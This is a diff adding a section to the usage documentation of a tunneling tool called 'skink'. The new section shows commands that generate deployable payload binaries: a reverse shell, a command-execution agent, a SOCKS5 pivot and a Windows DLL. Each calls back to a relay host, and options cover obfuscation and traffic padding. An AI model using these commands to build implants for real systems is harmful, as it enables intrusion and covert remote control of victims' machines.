@@ -96,6 +96,23 @@ skink --connect http://user:pass@proxy.host:3128 send --relay relay.example:9009
 ```
 Remote DNS is done by the proxy, so `.onion` resolves through Tor. Remember `--transport tcp|wss` (QUIC can't traverse a TCP proxy).
 
+### Payload generation (deployable tunnel binaries)
+```bash
+skink payload shell --relay relay:9090 --pass SECRET          # reverse shell
+skink payload exec  --relay relay:9090 --pass SECRET          # command exec agent
+skink payload socks --relay relay:9090 --pass SECRET          # SOCKS5 pivot
+skink payload dll   --relay relay:9090 --pass SECRET          # Windows DLL
+# Options:
+#   --outfile PATH        output path (default: auto-named)
+#   --os/--arch           cross-compile (e.g. --os windows --arch amd64)
+#   --garble              obfuscate with garble
+#   --heartbeat N         heartbeat interval (default: 30s)
+#   --subdomain X         fixed subdomain (random if empty)
+#   --dummy-traffic 30s   traffic padding
+#   --transport wss|quic  alternative transports
+```
+Config is baked into the binary via ldflags — no config files or env vars at runtime. Output is a standalone binary deployable on any target with outbound connectivity.
+
 ### Noise keypair
 ```bash
 skink noise-keygen      # prints a static Noise keypair (Noise_NK server auth; CLI consumption not yet wired)
